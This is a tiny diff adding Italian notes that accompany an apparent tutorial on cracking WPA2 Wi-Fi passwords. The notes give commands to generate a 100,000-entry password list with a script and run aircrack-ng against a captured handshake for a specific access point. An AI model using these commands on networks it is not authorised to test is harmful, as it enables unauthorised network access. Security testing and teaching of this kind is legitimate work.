@@ -1,0 +1,8 @@
+link all'articolo:
+https://www.hackerwebsecurity.com/craccare-password-wifi-con-chiave-wpa2-parte-4-di-6/
+comando da terminale :
+- python3 passGen.py
+- opzione: 3
+- numero di password da generare : 100000
+comando aircrack
+sudo aircrack-ng -w ./passwords_plain.txt -b f6:ba:eb:1e:14:62 DUMP-01.cap
